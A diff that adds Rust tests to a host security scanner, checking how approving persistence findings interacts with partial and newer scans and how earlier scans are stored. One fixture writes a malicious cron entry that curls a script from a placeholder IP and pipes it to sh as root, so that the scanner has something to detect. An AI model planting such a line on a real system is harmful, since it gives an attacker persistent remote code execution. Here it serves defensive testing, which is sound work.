@@ -945,3 +945,80 @@ fn the_whitelist_stays_readable_by_everyone_and_the_documents_say_why() {
         assert!(text.contains("readable by everyone") || text.contains("on purpose"), "{doc} does not say why");
     }
 }
+
+mod approvals_after_a_partial_scan {
+    use super::*;
+    use scanner::finding::Finding;
+
+    fn scan(places: &Places, modules: &[&str]) -> scanner::report::Report {
+        let request = Request::Scan {
+            modules: modules.iter().map(|m| m.to_string()).collect(),
+            tools: vec![],
+            deep_pid_scan: false,
+            baseline: None,
+        };
+        let reply = handle(&request, Mode::Read, Some(1000), places);
+        assert!(reply.ok, "{:?}", reply.error);
+        *reply.report.expect("report")
+    }
+
+    fn approve_it(f: &Finding) -> Request {
+        Request::ApproveFinding {
+            rule: f.rule.clone(),
+            title: f.title.clone(),
+            severity: f.severity,
+            subjects: f.subjects.clone(),
+        }
+    }
+
+    fn evil_cron(places: &Places) {
+        let path = places.root.path("/etc/cron.d/evil");
+        fs::create_dir_all(path.parent().expect("folder")).expect("mkdir");
+        fs::write(path, "* * * * * root curl http://203.0.113.9/x | sh\n").expect("write");
+    }
+
+    #[test]
+    fn a_scan_of_other_modules_does_not_take_away_what_an_earlier_scan_found() {
+        let dir = folder();
+        let places = places(dir.path());
+        evil_cron(&places);
+        let full = scan(&places, &["persistence"]);
+        let finding = full.findings.iter().find(|f| f.rule.starts_with("PERS-CRON")).expect("a cron finding").clone();
+        // a scan of one other module replaces the last scan
+        let partial = scan(&places, &["kernel"]);
+        assert!(!partial.findings.iter().any(|f| f.rule == finding.rule), "the other scan did not look at cron");
+        // the finding can still be hidden: root's earlier scan holds it, and no newer scan covered cron
+        let reply = handle(&approve_it(&finding), Mode::Change, Some(1000), &places);
+        assert!(reply.ok, "{:?}", reply.error);
+    }
+
+    #[test]
+    fn a_newer_scan_that_covered_the_module_and_no_longer_holds_it_vouches_for_nothing() {
+        let dir = folder();
+        let places = places(dir.path());
+        evil_cron(&places);
+        let first = scan(&places, &["persistence"]);
+        let finding = first.findings.iter().find(|f| f.rule.starts_with("PERS-CRON")).expect("a cron finding").clone();
+        // the file is gone, and a scan that covers cron says so
+        fs::remove_file(places.root.path("/etc/cron.d/evil")).expect("remove");
+        let second = scan(&places, &["persistence"]);
+        assert!(!second.findings.iter().any(|f| f.rule == finding.rule));
+        let reply = handle(&approve_it(&finding), Mode::Change, Some(1000), &places);
+        assert!(!reply.ok, "approved in advance of a finding that is gone");
+        assert!(reply.error.unwrap_or_default().contains("no longer holds it"), "says why");
+        assert!(!places.whitelist.exists(), "nothing was written");
+    }
+
+    #[test]
+    fn only_the_newest_few_earlier_scans_are_kept_and_only_root_can_enter_the_folder() {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = folder();
+        let places = places(dir.path());
+        for _ in 0..9 {
+            scan(&places, &["kernel"]);
+        }
+        let earlier = places.last_scan.with_file_name("earlier-scans");
+        assert_eq!(fs::read_dir(&earlier).expect("dir").count(), 6);
+        assert_eq!(fs::metadata(&earlier).expect("meta").permissions().mode() & 0o777, 0o700);
+    }
+}
